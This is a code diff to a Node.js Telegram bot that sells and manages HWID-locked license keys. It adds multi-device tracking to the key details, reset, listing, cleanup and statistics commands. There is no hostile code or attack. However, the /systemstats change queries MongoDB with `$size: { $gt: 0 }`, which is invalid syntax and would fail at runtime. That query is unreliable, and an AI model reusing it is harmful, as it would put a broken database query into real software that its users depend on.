+    const usedDevices = (k.hwids || []).length;
+    const lockIcon = isUnlimited ? '♾️ UNLIMITED' : `${usedDevices}/${maxD} devices used`;
+    let out = `🔍 KEY DETAILS\n\n🔑 ${k.key}\n📦 Panel: ${k.panel || 'DEFAULT'}\n📊 Status: ${statusIcon}\n📱 Mode: ${lockIcon}\n⏱️ Duration: ${k.durationLabel || '?'}\n⏰ Expires: ${new Date(k.expiry).toISOString()}\n⏳ Remaining: ${st.expired ? '0' : st.remainingText}\n`;
+    if (!isUnlimited && k.hwids && k.hwids.length > 0) {
+      out += `\n🆔 Devices:\n${k.hwids.map((h, i) => `${i + 1}. ${h.slice(0, 12)}...`).join('\n')}\n`;
+    }
     out += `👤 By: ${k.createdBy}${k.createdBy === MAIN_OWNER_ID ? ' (Owner)' : ''}\n`;
     bot.sendMessage(chatId, out);
   } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
@@ -1254,8 +1437,10 @@ bot.onText(/\/reset (.+)/, async (msg, match) => {
     const k = await KeyModel.findOne({ key: targetKey });
     if (!k) return bot.sendMessage(chatId, "❌ Not found!");
     if (chatId !== MAIN_OWNER_ID && k.createdBy !== chatId) return bot.sendMessage(chatId, `❌ Can only reset your own keys.`);
-    k.hwid = null; await k.save();
-    bot.sendMessage(chatId, `✅ HWID Reset! ${targetKey} unlocked.`);
+    k.hwid = null;
+    k.hwids = [];
+    await k.save();
+    bot.sendMessage(chatId, `✅ HWID Reset! ${targetKey} unlocked (all devices cleared).`);
   } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
@@ -1269,7 +1454,7 @@ bot.onText(/\/mykeys/, async (msg) => {
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
       const icon = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
-      const lock = k.deviceLimit === 'unlimited' ? '♾️' : (k.hwid ? "🔒" : "🔓");
+      const lock = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] | ${k.durationLabel || '?'} | ${icon} ${lock}\n`;
     });
     bot.sendMessage(chatId, m);
@@ -1326,7 +1511,7 @@ bot.onText(/\/resellerkeys(?: (.+))?/, async (msg, match) => {
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
       const s = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
-      const l = k.deviceLimit === 'unlimited' ? '♾️' : (k.hwid ? "🔒" : "🔓");
+      const l = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l})\n`;
     });
     bot.sendMessage(chatId, m);
@@ -1358,7 +1543,7 @@ bot.onText(/\/deloldkeys/, async (msg) => {
   if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Owner!");
   try {
     const currentTime = serverNow();
-    const result = await KeyModel.deleteMany({ $or: [{ expiry: { $lt: currentTime } }, { hwid: null }] });
+    const result = await KeyModel.deleteMany({ $or: [{ expiry: { $lt: currentTime } }, { hwid: null, hwids: { $size: 0 } }] });
     bot.sendMessage(chatId, `🧹 Removed ${result.deletedCount} old keys!`);
   } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
@@ -1373,7 +1558,7 @@ bot.onText(/\/allkeys/, async (msg) => {
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
       const s = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
-      const l = k.deviceLimit === 'unlimited' ? '♾️' : (k.hwid ? "🔒" : "🔓");
+      const l = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l}) [${k.createdBy}]\n`;
     });
     bot.sendMessage(chatId, m);
@@ -1388,7 +1573,7 @@ bot.onText(/\/systemstats/, async (msg) => {
     const pausedKeysCount = await KeyModel.countDocuments({ isPaused: true });
     const expiredKeys = await KeyModel.countDocuments({ expiry: { $lt: serverNow() }, isPaused: false });
     const activeKeys = totalKeys - expiredKeys - pausedKeysCount;
-    const lockedKeys = await KeyModel.countDocuments({ hwid: { $ne: null } });
+    const lockedKeys = await KeyModel.countDocuments({ $or: [{ hwid: { $ne: null } }, { hwids: { $size: { $gt: 0 } } }] });
     const unlimitedKeys = await KeyModel.countDocuments({ deviceLimit: 'unlimited' });
     const totalAdmins = await AdminModel.countDocuments();
     const maintenanceStatus = await isMaintenanceMode();
@@ -1427,4 +1612,4 @@ process.on('unhandledRejection', (reason) => console.error('Unhandled Rejection:
 
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`Server running on port ${PORT}`);
-});
+});===================
